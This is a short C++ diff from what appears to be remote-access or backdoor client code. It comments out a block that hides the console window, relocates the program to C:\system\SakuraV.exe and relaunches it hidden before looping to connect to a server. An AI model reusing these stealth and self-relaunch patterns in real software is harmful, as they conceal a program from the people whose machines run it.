@@ -68,7 +68,7 @@ void hideFolderCmd(const std::string& folderPath) {
 }
 
 int main() {
-	HWND hwnd = GetConsoleWindow();
+/*	HWND hwnd = GetConsoleWindow();
 	ShowWindow(hwnd, SW_HIDE);
 	std::string path = GetDir();
 	if (path !="C:\\system\\SakuraV.exe") {
@@ -81,7 +81,7 @@ int main() {
 		start_opening();
 		HINSTANCE result = ShellExecuteA(NULL, "open", "C:\\system\\SakuraV.exe", NULL, "C:\\system\\", SW_HIDE);
 		return 0;
-	}
+	}*/
 
 	//循环连接服务器
 	while (true) {
